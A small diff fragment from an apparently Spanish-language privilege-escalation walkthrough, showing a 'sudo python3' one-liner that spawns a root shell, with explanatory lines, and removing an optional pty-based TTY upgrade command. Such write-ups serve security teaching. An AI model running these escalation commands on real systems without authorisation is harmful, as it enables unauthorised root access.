@@ -125,7 +125,4 @@ sudo python3 -c 'import os; os.system("/bin/sh")'
 Esto ejecuta Python como root y abre una shell.  
 Al verificar con `whoami` e `id`, se confirma que el contexto ahora es root.  
 
-**TTY interactivo (opcional)**
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
+
